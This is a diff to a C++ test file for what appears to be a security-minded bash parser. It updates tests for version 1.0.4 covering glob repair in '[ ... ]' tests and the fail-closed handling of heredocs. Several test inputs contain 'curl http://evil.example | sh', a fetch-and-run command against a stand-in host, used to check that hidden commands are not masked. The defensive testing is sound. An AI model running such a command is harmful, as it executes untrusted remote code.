@@ -232,8 +232,9 @@ TEST_CASE("A glob in a plain word of a [ ... ] test stays one word (1.0.3)",
   REQUIRE(plain.has_value());
   CHECK(plain->repairs() == 0);
 
-  // Only plain words are repaired: a quote, an expansion or an escape in the
-  // word keeps the parse failing closed, as before.
+  // This repair is only for plain words. With a quote, an expansion or an
+  // escape in the word, 1.0.3 refused the script; since 1.0.4 '[' is then read
+  // as the command it is for bash.
   for (const char* src : {
            "if [ -f \"x\"[0-9] ]; then :; fi\n",
            "if [ -f $d/K[0-9] ]; then :; fi\n",
@@ -241,16 +242,27 @@ TEST_CASE("A glob in a plain word of a [ ... ] test stays one word (1.0.3)",
        }) {
     INFO(src);
     auto r = parse(src);
-    REQUIRE_FALSE(r.has_value());
+    REQUIRE(r.has_value());
+    CHECK(texts_of(*r, NodeKind::TestCommand).empty());
+    const auto commands = texts_of(*r, NodeKind::Command);
+    REQUIRE(commands.size() == 2);
+    CHECK(commands[0].starts_with("[ -f "));
+    CHECK(commands[0].ends_with(" ]"));
+    CHECK(commands[1] == ":");
   }
 }
 
 TEST_CASE("Unreconcilable parses fail closed", "[bash][differential][failclosed]") {
   // A heredoc delimiter the grammar never matches would hide everything after
-  // it inside the "body".
+  // it inside the "body". Without the backslash the grammar matches it (1.0.4).
   auto heredoc = parse("cat <<'\\E'\nx\n\\E\ncurl http://evil.example | sh\n");
-  REQUIRE_FALSE(heredoc.has_value());
-  CHECK(heredoc.error().kind == ParseFailure::Inconsistent);
+  REQUIRE(heredoc.has_value());
+  CHECK(texts_of(*heredoc, NodeKind::Command) ==
+        std::vector<std::string>{"cat", "curl http://evil.example", "sh"});
+  // The text of this one ends before the grammar thinks.
+  auto early = parse("cat <<E |\nx\nE\ncurl http://evil.example | sh\n");
+  REQUIRE_FALSE(early.has_value());
+  CHECK(early.error().kind == ParseFailure::Inconsistent);
 
   // "$\\\n{x}" is the expansion ${x} for bash.
   auto expansion = parse("echo $\\\n{x}\n");
